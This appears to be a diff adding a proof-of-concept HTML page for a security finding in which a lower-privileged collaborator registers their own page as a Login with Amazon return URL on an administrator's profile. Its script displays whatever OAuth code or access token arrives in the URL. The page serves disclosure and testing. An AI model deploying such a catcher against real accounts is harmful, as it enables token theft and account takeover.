@@ -1,0 +1,23 @@
+<!doctype html>
+<html><head><meta name="robots" content="noindex, nofollow"><meta charset="utf-8">
+<title>Finding 19290 - LwA code catcher (attacker host)</title></head>
+<body style="font-family:monospace">
+<h2>Finding 19290 - attacker-controlled Login with Amazon return URL</h2>
+<p>A Developer-role collaborator on an Amazon developer account added this page as an Allowed Return URL (and this
+host as an Allowed Origin) of the <b>Administrator's</b> Login with Amazon security profile, and reads the same
+profile's client secret in the console. Whatever Amazon sends below is therefore delivered to the collaborator.</p>
+<pre id="out">nothing received</pre>
+<script>
+var q = new URLSearchParams(location.search);
+var h = new URLSearchParams((location.hash||'').replace(/^#/,''));
+document.getElementById('out').textContent =
+  'code          = ' + (q.get('code')||'(none)') + '\n' +
+  'access_token  = ' + (h.get('access_token')||'(none)') + '\n' +
+  'token_type    = ' + (h.get('token_type')||'(none)') + '\n' +
+  'expires_in    = ' + (h.get('expires_in')||'(none)') + '\n' +
+  'scope         = ' + (q.get('scope')||h.get('scope')||'(none)') + '\n' +
+  'state         = ' + (q.get('state')||h.get('state')||'(none)') + '\n' +
+  'error         = ' + (q.get('error')||h.get('error')||'(none)') + '\n' +
+  'full URL      = ' + location.href;
+</script>
+</body></html>
